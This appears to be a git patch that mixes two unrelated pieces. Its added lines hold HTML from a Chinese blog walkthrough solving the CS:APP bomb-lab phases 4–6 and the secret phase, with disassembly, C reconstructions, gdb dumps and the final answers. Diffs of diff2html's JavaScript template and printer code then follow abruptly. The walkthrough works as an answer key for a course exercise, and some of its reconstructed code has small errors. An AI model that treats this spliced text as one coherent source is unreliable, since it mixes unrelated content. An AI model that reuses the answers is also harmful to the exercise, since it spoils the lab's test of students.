+		<span class="n">rdx</span> <span class="o">=</span> <span class="n">rcx</span> <span class="o">-</span> <span class="mi">1</span><span class="p">;</span>
+		<span class="n">rax</span> <span class="o">=</span> <span class="n">func4</span><span class="p">(</span><span class="n">rdi</span><span class="p">,</span> <span class="n">rsi</span><span class="p">,</span> <span class="n">rdx</span><span class="p">);</span>
+		<span class="n">rax</span> <span class="o">=</span> <span class="n">rax</span> <span class="o">*</span> <span class="mi">2</span><span class="p">;</span>
+	<span class="p">}</span><span class="k">else</span> <span class="k">if</span><span class="p">(</span><span class="n">ecx</span> <span class="o">==</span> <span class="n">edi</span><span class="p">){</span>
+		<span class="n">rax</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+	<span class="p">}</span><span class="k">else</span><span class="p">{</span>
+    <span class="n">esi</span> <span class="o">=</span> <span class="n">rcx</span> <span class="o">+</span> <span class="mi">1</span><span class="p">;</span>
+    <span class="n">rax</span> <span class="o">=</span> <span class="n">func4</span><span class="p">(</span><span class="n">rdi</span><span class="p">,</span> <span class="n">rsi</span><span class="p">,</span> <span class="n">rdx</span><span class="p">);</span>
+    <span class="n">rax</span> <span class="o">=</span> <span class="n">rax</span> <span class="o">*</span> <span class="mi">2</span> <span class="o">+</span> <span class="mi">1</span><span class="p">;</span>
+	<span class="p">}</span>
+	<span class="k">return</span> <span class="n">rax</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>在根据调用是的限制条件知道可以转化为</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">func4</span><span class="p">(</span><span class="n">x</span><span class="p">,</span> <span class="n">y</span><span class="p">,</span> <span class="n">z</span><span class="p">){</span>
+	<span class="n">tmp</span> <span class="o">=</span> <span class="n">z</span> <span class="o">-</span> <span class="n">y</span> <span class="o">+</span> <span class="p">(</span><span class="n">z</span> <span class="o">&lt;</span> <span class="n">y</span> <span class="o">?</span> <span class="mi">1</span> <span class="o">:</span> <span class="mi">0</span><span class="p">);</span>
+	<span class="n">tmp</span> <span class="o">&gt;&gt;=</span> <span class="mi">1</span><span class="p">;</span>
+	<span class="n">tmp</span> <span class="o">+=</span> <span class="n">y</span><span class="p">;</span>
+	<span class="c1">//tmp 实际上就是 (y + z) / 2;</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">tmp</span> <span class="o">&gt;</span> <span class="n">x</span><span class="p">){</span>
+		<span class="n">ans</span> <span class="o">=</span> <span class="n">func4</span><span class="p">(</span><span class="n">x</span><span class="p">,</span> <span class="n">y</span><span class="p">,</span> <span class="n">tmp</span> <span class="o">-</span> <span class="mi">1</span><span class="p">);</span>
+		<span class="n">ans</span> <span class="o">=</span> <span class="n">ans</span> <span class="o">*</span> <span class="mi">2</span><span class="p">;</span>
+	<span class="p">}</span><span class="k">else</span> <span class="k">if</span><span class="p">(</span><span class="n">tmp</span> <span class="o">==</span> <span class="n">x</span><span class="p">){</span>
+		<span class="n">ans</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+	<span class="p">}</span><span class="k">else</span><span class="p">{</span>
+    <span class="n">ans</span> <span class="o">=</span> <span class="n">func4</span><span class="p">(</span><span class="n">x</span><span class="p">,</span> <span class="n">tmp</span> <span class="o">+</span> <span class="mi">1</span><span class="p">,</span> <span class="n">z</span><span class="p">);</span>
+    <span class="n">ans</span> <span class="o">=</span> <span class="n">ans</span> <span class="o">*</span> <span class="mi">2</span> <span class="o">+</span> <span class="mi">1</span><span class="p">;</span>
+	<span class="p">}</span>
+	<span class="k">return</span> <span class="n">rax</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>可以看出其实就是一个二分查找的算法，而让ans为0的方法是，始终保证<code class="language-plaintext highlighter-rouge">x</code>，在中值的左边，直到找到中间值为<code class="language-plaintext highlighter-rouge">x</code>时。</p> <p>始终选择左边的中间值如下：</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>( 0 + 15 ）/ 2 = 7
+( 0 + 7  ) / 2 = 3
+( 0 + 3  ) / 2 = 1
+( 0 + 1  ) / 2 = 0
+</code></pre></div></div> <p>所有最终第一个数可以是<code class="language-plaintext highlighter-rouge">7,3,1,0</code>，第二个数为<code class="language-plaintext highlighter-rouge">0</code></p> <h3 id="phase_5">phase_5</h3> <p>本题有一点真正破解的的感觉了，通过汇编代码会发现，整个过程分为三个阶段，我将逐一解释，为方便起见，我会给字符串以<code class="language-plaintext highlighter-rouge">a,b,c</code>命名。</p> <h4 id="1-确保读入的字符串a长度为6并进入一个循环">1. 确保读入的字符串a长度为6，并进入一个循环</h4> <p>这里的代码没有什么特别的，但是有一个与解题无关的小细节小细节，</p> <pre><code class="language-asm">  40106a:	64 48 8b 04 25 28 00 	mov    %fs:0x28,%rax
+  401071:	00 00
+  401073:	48 89 44 24 18       	mov    %rax,0x18(%rsp)
+  ...
+  4010de:	64 48 33 04 25 28 00 	xor    %fs:0x28,%rax
+  4010e5:	00 00
+  4010e7:	74 05                	je     4010ee &lt;phase_5+0x8c&gt;
+  4010e9:	e8 42 fa ff ff       	call   400b30 &lt;__stack_chk_fail@plt&gt;
+</code></pre> <p>这里实际上是在栈中偏移为<code class="language-plaintext highlighter-rouge">0x18</code>的地方放置一个用于验证的验证码，确保在函数返回是能找到正确的返回地址，防止出现通过读入字符串而破坏栈，从而植入非法地址的问题。</p> <h4 id="2-通过a获取新字符串">2. 通过a获取新字符串</h4> <p>核心代码如下</p> <pre><code class="language-asm">  40108b:	0f b6 0c 03          	movzbl (%rbx,%rax,1),%ecx
+  40108f:	88 0c 24             	mov    %cl,(%rsp)
+  401092:	48 8b 14 24          	mov    (%rsp),%rdx
+  401096:	83 e2 0f             	and    $0xf,%edx
+  401099:	0f b6 92 b0 24 40 00 	movzbl 0x4024b0(%rdx),%edx
+  4010a0:	88 54 04 10          	mov    %dl,0x10(%rsp,%rax,1)
+</code></pre> <p>我们可以看到，其中<code class="language-plaintext highlighter-rouge">rax</code>相当于字符串的偏移量，取出的字符串也只需要其低位的字，又以该字为偏移量到<code class="language-plaintext highlighter-rouge">0x4024b0</code>中取出一个字，并放在栈中的指定位置。</p> <p>我们通过gdb打印出<code class="language-plaintext highlighter-rouge">0x4024b0</code>处的字符串（可以看作是一个对应的哈希表）</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> x/s 0x4024b0
+0x4024b0 &lt;array.3449&gt;:  <span class="s2">"maduiersnfotvbylSo you think you can stop the bomb with ctrl-c, do you?"</span>
+</code></pre></div></div> <p>我们指需要前16个字符，因为取出低位最多访问16个字符</p> <p>抽象出的代码如下</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kt">char</span> <span class="o">*</span> <span class="n">str</span> <span class="o">=</span> <span class="s">"xxxxxx"</span> <span class="c1">//输入的字符串</span>
+<span class="k">const</span> <span class="kt">char</span> <span class="o">*</span> <span class="n">hash</span> <span class="o">=</span> <span class="s">"maduiersnfotvbyl"</span><span class="p">;</span> <span class="c1">//0x4024b0</span>
+<span class="kt">char</span> <span class="n">ans</span><span class="p">[</span><span class="mi">7</span><span class="p">];</span> <span class="c1">//0x10(%rsp)</span>
+<span class="k">for</span><span class="p">(</span><span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="mi">6</span><span class="p">;</span> <span class="o">++</span><span class="n">i</span><span class="p">){</span>
+  <span class="n">ans</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">=</span> <span class="n">hash</span><span class="p">[</span><span class="n">str</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">&amp;</span> <span class="mh">0xf</span><span class="p">];</span>
+<span class="p">}</span>
+<span class="n">ans</span><span class="p">[</span><span class="mi">6</span><span class="p">]</span> <span class="o">=</span> <span class="sc">'\0'</span><span class="p">;</span>  <span class="c1">//4010ae: movb   $0x0,0x16(%rsp)</span>
+</code></pre></div></div> <h4 id="3-比较生成的字符串和秘密表">3. 比较生成的字符串和秘密表</h4> <p>最终的密码放在<code class="language-plaintext highlighter-rouge">0x40245e</code>的位置处，通过<code class="language-plaintext highlighter-rouge">gdb</code>可知为<code class="language-plaintext highlighter-rouge">flyers</code>，因此只要能让我们输入的字符串作为键产生相应的值即可。具体如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>'f' &lt;=&gt; hash[0x9]
+'l' &lt;=&gt; hash[0xd]
+'y' &lt;=&gt; hash[0xc]
+'e' &lt;=&gt; hash[0x5]
+'r' &lt;=&gt; hash[0x6]
+'s' &lt;=&gt; hash[0x7]
+</code></pre></div></div> <p>通过键入<code class="language-plaintext highlighter-rouge">man ascii</code>找到任意对应的值字符即可，我选择的是<code class="language-plaintext highlighter-rouge">IONEFG</code></p> <h3 id="phase_6">phase_6</h3> <p>在最开始的部分和<code class="language-plaintext highlighter-rouge">phase_2</code>一样通过字符串将6个整数读入栈中，接下来的代码将分为以下几个部分</p> <h4 id="1-双重循环">1. 双重循环</h4> <p>首先看代码从<code class="language-plaintext highlighter-rouge"> 0x40110e</code>到<code class="language-plaintext highlighter-rouge">0x401151</code>的部分。</p> <p>这里的<code class="language-plaintext highlighter-rouge">r13</code>代表外层循环的位置，<code class="language-plaintext highlighter-rouge">r12d</code>代表外层指针索引，可以抽象为以代码</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kt">int</span> <span class="n">arr</span><span class="p">[</span><span class="mi">6</span><span class="p">];</span> <span class="c1">//6个数</span>
+<span class="k">for</span><span class="p">(</span><span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="mi">6</span><span class="p">;</span> <span class="o">++</span><span class="n">i</span><span class="p">){</span>
+  <span class="k">if</span><span class="p">(</span><span class="n">arr</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">&lt;</span> <span class="mi">1</span> <span class="o">||</span> <span class="n">arr</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">&gt;</span> <span class="mi">6</span><span class="p">){</span>
+    <span class="n">explode_bomb</span><span class="p">();</span>
+  <span class="p">}</span>
+  <span class="k">for</span><span class="p">(</span><span class="n">j</span> <span class="o">=</span> <span class="n">i</span><span class="p">;</span> <span class="n">j</span> <span class="o">&lt;</span> <span class="mi">6</span><span class="p">;</span> <span class="o">++</span><span class="n">j</span><span class="p">){</span>
+    <span class="k">if</span><span class="p">(</span><span class="n">arr</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">==</span> <span class="n">arr</span><span class="p">[</span><span class="n">j</span><span class="p">]){</span>
+      <span class="n">explode_bomb</span><span class="p">();</span>
+    <span class="p">}</span>
+  <span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>说明这6个数互不相同其都在[1,6]之间，也就是1到6的排列。<del>(难怪官方要限制测试数量，这里写个脚本暴力测试只需要最多5! = 120次就可以测出答案)</del></p> <h4 id="2-数据修改">2. 数据修改</h4> <p>代码从<code class="language-plaintext highlighter-rouge"> 0x401153</code>到<code class="language-plaintext highlighter-rouge">0x40116d</code>的部分，将数据都用7减去</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">for</span><span class="p">(</span><span class="n">i</span> <span class="o">=</span> <span class="mi">0</span> <span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="mi">6</span><span class="p">;</span> <span class="o">++</span><span class="n">i</span><span class="p">){</span>
+  <span class="n">arr</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">=</span> <span class="mi">7</span> <span class="o">-</span> <span class="n">arr</span><span class="p">[</span><span class="n">i</span><span class="p">];</span>
+<span class="p">}</span>
+</code></pre></div></div> <h4 id="3链表查询">3.链表查询</h4> <p>代码从<code class="language-plaintext highlighter-rouge"> 0x40116f</code>到<code class="language-plaintext highlighter-rouge">0x4011a9</code>的部分。</p> <p>我们看到<code class="language-plaintext highlighter-rouge">rdx</code>存储的实际上是<code class="language-plaintext highlighter-rouge">0x6032d0</code>，而其变换方式是<code class="language-plaintext highlighter-rouge">mov 0x8(%rdx),%rdx</code>，也就是说将代码当前位置偏移8B位置下的数据作存入<code class="language-plaintext highlighter-rouge">rdx</code>中，实际上就是</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">struct</span> <span class="n">node</span><span class="p">{</span>
+	<span class="kt">long</span> <span class="n">data</span><span class="p">;</span> <span class="c1">//数据为8B</span>
+	<span class="k">struct</span> <span class="n">node</span><span class="o">*</span> <span class="n">next</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>这样一个结构的链表的遍历方式。</p> <p>而在代码中又通过<code class="language-plaintext highlighter-rouge">arr[i]</code>作为其控制遍历的位置，并将地址存入栈中，可以将这部分代码表示为</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">struct</span> <span class="n">node</span><span class="o">*</span>  <span class="n">keys</span><span class="p">[</span><span class="mi">6</span><span class="p">];</span> <span class="c1">//0x20(%rsp）</span>
+<span class="k">struct</span> <span class="n">node</span><span class="o">*</span> <span class="n">first</span> <span class="o">=</span> <span class="mh">0x6032d0</span><span class="p">;</span> <span class="c1">//头结点位置</span>
+<span class="k">for</span><span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span> <span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="mi">6</span><span class="p">;</span> <span class="o">++</span><span class="n">i</span><span class="p">){</span>
+	<span class="kt">int</span> <span class="n">times</span> <span class="o">=</span> <span class="n">arr</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">-</span> <span class="mi">1</span><span class="p">;</span>
+	<span class="k">struct</span> <span class="n">node</span> <span class="o">*</span> <span class="n">tmp</span> <span class="o">=</span> <span class="n">first</span><span class="p">;</span>
+	<span class="k">while</span><span class="p">(</span><span class="n">times</span><span class="o">--</span><span class="p">){</span>
+		<span class="n">tmp</span> <span class="o">=</span> <span class="n">tmp</span> <span class="o">-&gt;</span> <span class="n">next</span><span class="p">;</span>
+	<span class="p">}</span>
+	<span class="n">keys</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">=</span> <span class="n">tmp</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div> <h4 id="4将结点值重新赋值">4.将结点值重新赋值</h4> <p>代码从<code class="language-plaintext highlighter-rouge"> 0x4011ab</code>到<code class="language-plaintext highlighter-rouge">0x4011d0</code>的部分。</p> <p>在这里<code class="language-plaintext highlighter-rouge">rcx</code>可以理解为新链表的当前指针。</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">struct</span> <span class="n">node</span><span class="o">*</span> <span class="n">current</span> <span class="o">=</span> <span class="n">keys</span><span class="p">[</span><span class="mi">0</span><span class="p">];</span>
+<span class="k">while</span><span class="p">(</span><span class="mi">1</span><span class="p">){</span>
+	<span class="kt">long</span> <span class="n">rdx</span> <span class="o">=</span> <span class="n">keys</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="o">-&gt;</span><span class="n">data</span><span class="p">;</span>
+	<span class="n">current</span><span class="o">-&gt;</span><span class="n">next</span><span class="o">-&gt;</span><span class="n">data</span> <span class="o">=</span> <span class="n">rdx</span><span class="p">;</span>
+	<span class="n">i</span><span class="o">++</span><span class="p">;</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">i</span> <span class="o">&gt;=</span> <span class="mi">6</span><span class="p">)</span> <span class="k">break</span><span class="p">;</span>
+	<span class="n">current</span> <span class="o">=</span> <span class="n">key</span><span class="p">[</span><span class="n">i</span><span class="p">];</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>这一步相当于将链表的值按照<code class="language-plaintext highlighter-rouge">keys</code>中的顺序重新赋值</p> <h4 id="5判断结点是否满足关系">5.判断结点是否满足关系</h4> <p>代码从<code class="language-plaintext highlighter-rouge"> 0x4011da</code>到<code class="language-plaintext highlighter-rouge">0x4011f5</code>的部分。</p> <p>可以将<code class="language-plaintext highlighter-rouge">rbx</code>看作当前指针<code class="language-plaintext highlighter-rouge">current</code>，这里有个坑在于虽然数据存储的8B，但是在比较时却只使用其中4位。</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">5</span><span class="p">;</span>
+<span class="n">current</span> <span class="o">=</span> <span class="n">keys</span><span class="p">[</span><span class="mi">0</span><span class="p">];</span>
+<span class="k">while</span><span class="p">(</span><span class="n">i</span><span class="o">--</span><span class="p">){</span>
+  <span class="k">struct</span> <span class="n">node</span><span class="o">*</span> <span class="n">next</span> <span class="o">=</span> <span class="n">current</span><span class="o">-&gt;</span><span class="n">next</span><span class="p">;</span>  <span class="c1">// rax</span>
+  <span class="k">if</span><span class="p">((</span><span class="kt">int</span><span class="p">)</span><span class="n">curret</span><span class="o">-&gt;</span><span class="n">data</span> <span class="o">&lt;</span> <span class="p">(</span><span class="kt">int</span><span class="p">)</span><span class="n">next</span><span class="o">-&gt;</span><span class="n">data</span><span class="p">){</span> <span class="c1">//</span>
+      <span class="n">explode_bomb</span><span class="p">();</span>
+  <span class="p">}</span>
+  <span class="n">current</span> <span class="o">=</span> <span class="n">next</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>可以看出需要数据在链表中顺序排列</p> <h4 id="6通过分析结果反推密码">6.通过分析结果反推密码</h4> <p>我们通过gdb以此查找处链表中的数据如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>node1: 0x014c
+node2: 0x00a8
+node3: 0x039c
+node4: 0x02b3
+node5: 0x01dd
+node6: 0x01bb
+</code></pre></div></div> <p>所以需要保证其数据为排列为<code class="language-plaintext highlighter-rouge">3 4 5 6 1 2</code>，又因为在第2步用7将数据去补数，所以转换后为<code class="language-plaintext highlighter-rouge">4 3 2 1 6 5</code></p> <h3 id="结束了彩蛋">结束了？（彩蛋）</h3> <p>将所有结果按行写入文件<code class="language-plaintext highlighter-rouge">key.txt</code>后，执行<code class="language-plaintext highlighter-rouge">./bomb key.txt</code>，会得到以下结果</p> <p><img src="https://pic4.zhimg.com/80/v2-9b3695afc8bac4451a797bbe9360cc4c.png" alt="执行结果"/></p> <p>但是在看汇编代码时可以看到其实本实验还有一个隐藏部分，在<code class="language-plaintext highlighter-rouge">phase_defused</code>中会尝试从有个这样<code class="language-plaintext highlighter-rouge">sscanf(0x603870, "%d %d %s", rdx, rcx, r8)</code>的函数调用，输入串中读入一个<code class="language-plaintext highlighter-rouge">"%d %d %s"</code>的数据，并比较其中的<code class="language-plaintext highlighter-rouge">%s</code>是否为<code class="language-plaintext highlighter-rouge">"DrEvil"</code>，如果符合条件将进入隐藏函数<code class="language-plaintext highlighter-rouge">secret_phase</code></p> <p>我们看到这个函数 <code class="language-plaintext highlighter-rouge">secret_phase</code>中只需判断函数<code class="language-plaintext highlighter-rouge">fun7($6030f0, input) == 2</code>即可，函数<code class="language-plaintext highlighter-rouge">fun7()</code>表示如下</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1">//x($edi) y($esi)</span>
+<span class="kt">int</span> <span class="nf">fun7</span><span class="p">(</span><span class="kt">void</span><span class="o">*</span> <span class="n">x</span><span class="p">,</span> <span class="kt">void</span><span class="o">*</span> <span class="n">y</span><span class="p">){</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">x</span> <span class="o">==</span> <span class="mi">0</span><span class="p">){</span>
+		<span class="k">return</span> <span class="mh">0xfffffffff</span><span class="p">;</span>
+	<span class="p">}</span>
+	<span class="k">if</span><span class="p">(</span><span class="o">*</span><span class="p">(</span><span class="kt">int</span> <span class="o">*</span><span class="p">)</span><span class="n">x</span> <span class="o">&gt;</span> <span class="o">*</span><span class="p">(</span><span class="kt">int</span> <span class="o">*</span><span class="p">)</span><span class="n">y</span><span class="p">){</span><span class="c1">//part1</span>
+		<span class="k">return</span> <span class="n">fun7</span><span class="p">(</span><span class="n">x</span><span class="o">+</span><span class="mh">0x8</span><span class="p">,</span> <span class="n">y</span><span class="p">)</span> <span class="o">*</span> <span class="mi">2</span><span class="p">;</span>
+	<span class="p">}</span><span class="k">else</span> <span class="k">if</span><span class="p">(</span><span class="o">*</span><span class="p">(</span><span class="kt">int</span> <span class="o">*</span><span class="p">)</span><span class="n">x</span> <span class="o">==</span> <span class="o">*</span><span class="p">(</span><span class="kt">int</span> <span class="o">*</span><span class="p">)</span><span class="n">y</span><span class="p">){</span><span class="c1">//part2</span>
+		<span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
+	<span class="p">}</span><span class="k">else</span> <span class="k">if</span><span class="p">(</span><span class="o">*</span><span class="p">(</span><span class="kt">int</span> <span class="o">*</span><span class="p">)</span><span class="n">x</span> <span class="o">&lt;</span> <span class="o">*</span><span class="p">(</span><span class="kt">int</span> <span class="o">*</span><span class="p">)</span><span class="n">y</span><span class="p">){</span><span class="c1">//part3</span>
+		<span class="k">return</span> <span class="n">fun7</span><span class="p">(</span><span class="n">x</span><span class="o">+</span><span class="mh">0x10</span><span class="p">,</span> <span class="n">y</span><span class="p">)</span><span class="o">*</span><span class="mi">2</span> <span class="o">+</span> <span class="mi">1</span><span class="p">;</span>
+	<span class="p">}</span>
+<span class="p">}</span>
 
--    if (!config.noCache) {
-+    if (!this.config.noCache) {
-       template = this._readFromCache(templateKey);
-     }
+</code></pre></div></div> <p>为保证达到目的，画出递归栈可知道，需要保证递归栈中的顺序为<code class="language-plaintext highlighter-rouge">part2 part3 part1</code> （从栈顶向下看）即可。使用gdb查看内存情况如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>(gdb) x/16x 0x6030f0    //需要知道 n1 + 8 存储的地址
+0x6030f0 &lt;n1&gt;:  0x24    0x00    0x00    0x00    0x00    0x00    0x00    0x00
+0x6030f8 &lt;n1+8&gt;:        0x10    0x31    0x60    0x00    0x00    0x00    0x00   0x00
 
-@@ -53,6 +53,7 @@
+(gdb) x/24x 0x603110		//需要知道 n21 + 16 存储的地址
+0x603110 &lt;n21&gt;: 0x08    0x00    0x00    0x00    0x00    0x00    0x00    0x00
+0x603118 &lt;n21+8&gt;:       0x90    0x31    0x60    0x00    0x00    0x00    0x00    0x00
+0x603120 &lt;n21+16&gt;:      0x50    0x31    0x60    0x00    0x00    0x00    0x00    0x00
 
-     try {
-       if (fs.readFileSync) {
-+        var templatesPath = path.resolve(__dirname, 'templates');
-         var templatePath = path.join(templatesPath, templateKey);
-         var templateContent = fs.readFileSync(templatePath + '.mustache', 'utf8');
-         template = hogan.compile(templateContent);
-@@ -66,12 +67,16 @@
-   };
-
-   HoganJsUtils.prototype._readFromCache = function(templateKey) {
--    return hoganTemplates[templateKey];
-+    return extraTemplates[templateKey] || hoganTemplates[templateKey];
-   };
-
-   HoganJsUtils.prototype._templateKey = function(namespace, view) {
-     return namespace + '-' + view;
-   };
-
--  module.exports.HoganJsUtils = new HoganJsUtils();
-+  HoganJsUtils.prototype.compile = function(templateStr) {
-+    return hogan.compile(templateStr);
-+  };
-+
-+  module.exports.HoganJsUtils = HoganJsUtils;
- })();
-diff --git a/src/html-printer.js b/src/html-printer.js
-index 585d5b66..13f83047 100644
---- a/src/html-printer.js
-+++ b/src/html-printer.js
-@@ -8,6 +8,7 @@
- (function() {
-   var LineByLinePrinter = require('./line-by-line-printer.js').LineByLinePrinter;
-   var SideBySidePrinter = require('./side-by-side-printer.js').SideBySidePrinter;
-+  var FileListPrinter = require('./file-list-printer.js').FileListPrinter;
-
-   function HtmlPrinter() {
-   }
-@@ -22,5 +23,10 @@
-     return sideBySidePrinter.generateSideBySideJsonHtml(diffFiles);
-   };
-
-+  HtmlPrinter.prototype.generateFileListSummary = function(diffJson, config) {
-+    var fileListPrinter = new FileListPrinter(config);
-+    return fileListPrinter.generateFileList(diffJson);
-+  };
-+
-   module.exports.HtmlPrinter = new HtmlPrinter();
- })();
-diff --git a/src/line-by-line-printer.js b/src/line-by-line-printer.js
-index b07eb53c..d230bedd 100644
---- a/src/line-by-line-printer.js
-+++ b/src/line-by-line-printer.js
-@@ -11,7 +11,8 @@
-   var utils = require('./utils.js').Utils;
-   var Rematch = require('./rematch.js').Rematch;
-
--  var hoganUtils = require('./hoganjs-utils.js').HoganJsUtils;
-+  var hoganUtils;
-+
-   var genericTemplatesPath = 'generic';
-   var baseTemplatesPath = 'line-by-line';
-   var iconsBaseTemplatesPath = 'icon';
-@@ -19,6 +20,9 @@
-
-   function LineByLinePrinter(config) {
-     this.config = config;
-+
-+    var HoganJsUtils = require('./hoganjs-utils.js').HoganJsUtils;
-+    hoganUtils = new HoganJsUtils(config);
-   }
-
-   LineByLinePrinter.prototype.makeFileDiffHtml = function(file, diffs) {
-diff --git a/src/side-by-side-printer.js b/src/side-by-side-printer.js
-index bbf1dc8d..5e3033b3 100644
---- a/src/side-by-side-printer.js
-+++ b/src/side-by-side-printer.js
-@@ -11,7 +11,8 @@
-   var utils = require('./utils.js').Utils;
-   var Rematch = require('./rematch.js').Rematch;
-
--  var hoganUtils = require('./hoganjs-utils.js').HoganJsUtils;
-+  var hoganUtils;
-+
-   var genericTemplatesPath = 'generic';
-   var baseTemplatesPath = 'side-by-side';
-   var iconsBaseTemplatesPath = 'icon';
-@@ -26,6 +27,9 @@
-
-   function SideBySidePrinter(config) {
-     this.config = config;
-+
-+    var HoganJsUtils = require('./hoganjs-utils.js').HoganJsUtils;
-+    hoganUtils = new HoganJsUtils(config);
-   }
-
-   SideBySidePrinter.prototype.makeDiffHtml = function(file, diffs) {
-diff --git a/test/file-list-printer-tests.js b/test/file-list-printer-tests.js
-index a502a46f..60ea3208 100644
---- a/test/file-list-printer-tests.js
-+++ b/test/file-list-printer-tests.js
-@@ -1,6 +1,6 @@
- var assert = require('assert');
-
--var fileListPrinter = require('../src/file-list-printer.js').FileListPrinter;
-+var fileListPrinter = new (require('../src/file-list-printer.js').FileListPrinter)();
-
- describe('FileListPrinter', function() {
-   describe('generateFileList', function() {
-diff --git a/test/hogan-cache-tests.js b/test/hogan-cache-tests.js
-index 190bf6f8..3bb754ac 100644
---- a/test/hogan-cache-tests.js
-+++ b/test/hogan-cache-tests.js
-@@ -1,6 +1,6 @@
- var assert = require('assert');
-
--var HoganJsUtils = require('../src/hoganjs-utils.js').HoganJsUtils;
-+var HoganJsUtils = new (require('../src/hoganjs-utils.js').HoganJsUtils)();
- var diffParser = require('../src/diff-parser.js').DiffParser;
-
- describe('HoganJsUtils', function() {
-@@ -21,16 +21,28 @@ describe('HoganJsUtils', function() {
-       });
-       assert.equal(emptyDiffHtml, result);
-     });
-+
-     it('should render view without cache', function() {
-       var result = HoganJsUtils.render('generic', 'empty-diff', {
-         contentClass: 'd2h-code-line',
-         diffParser: diffParser
-       }, {noCache: true});
--      assert.equal(emptyDiffHtml + '\n', result);
-+      assert.equal(emptyDiffHtml, result);
-     });
-+
-     it('should return null if template is missing', function() {
--      var result = HoganJsUtils.render('generic', 'missing-template', {}, {noCache: true});
-+      var hoganUtils = new (require('../src/hoganjs-utils.js').HoganJsUtils)({noCache: true});
-+      var result = hoganUtils.render('generic', 'missing-template', {});
-       assert.equal(null, result);
-     });
-+
-+    it('should allow templates to be overridden', function() {
-+      var emptyDiffTemplate = HoganJsUtils.compile('&lt;p&gt;&lt;/p&gt;');
-+
-+      var config = {templates: {'generic-empty-diff': emptyDiffTemplate}};
-+      var hoganUtils = new (require('../src/hoganjs-utils.js').HoganJsUtils)(config);
-+      var result = hoganUtils.render('generic', 'empty-diff', {myName: 'Rodrigo Fernandes'});
-+      assert.equal('&lt;p&gt;Rodrigo Fernandes&lt;/p&gt;', result);
-+    });
-   });
- });
-diff --git a/test/line-by-line-tests.js b/test/line-by-line-tests.js
-index 1cd92073..8869b3df 100644
---- a/test/line-by-line-tests.js
-+++ b/test/line-by-line-tests.js
-@@ -14,7 +14,7 @@ describe('LineByLinePrinter', function() {
-         '            File without changes\n' +
-         '        &lt;/div&gt;\n' +
-         '    &lt;/td&gt;\n' +
--        '&lt;/tr&gt;\n';
-+        '&lt;/tr&gt;';
-
-       assert.equal(expected, fileHtml);
-     });
-@@ -422,7 +422,6 @@ describe('LineByLinePrinter', function() {
-         '        &lt;/div&gt;\n' +
-         '    &lt;/td&gt;\n' +
-         '&lt;/tr&gt;\n' +
--        '\n' +
-         '                &lt;/tbody&gt;\n' +
-         '            &lt;/table&gt;\n' +
-         '        &lt;/div&gt;\n' +
-diff --git a/test/side-by-side-printer-tests.js b/test/side-by-side-printer-tests.js
-index 76625f8e..771daaa5 100644
---- a/test/side-by-side-printer-tests.js
-+++ b/test/side-by-side-printer-tests.js
-@@ -14,7 +14,7 @@ describe('SideBySidePrinter', function() {
-         '            File without changes\n' +
-         '        &lt;/div&gt;\n' +
-         '    &lt;/td&gt;\n' +
--        '&lt;/tr&gt;\n';
-+        '&lt;/tr&gt;';
-
-       assert.equal(expectedRight, fileHtml.right);
-       assert.equal(expectedLeft, fileHtml.left);
-@@ -324,7 +324,6 @@ describe('SideBySidePrinter', function() {
-         '        &lt;/div&gt;\n' +
-         '    &lt;/td&gt;\n' +
-         '&lt;/tr&gt;\n' +
--        '\n' +
-         '                    &lt;/tbody&gt;\n' +
-         '                &lt;/table&gt;\n' +
-         '            &lt;/div&gt;\n' +
-
-From f3cadb96677d0eb82fc2752dc3ffbf35ca9b5bdb Mon Sep 17 00:00:00 2001
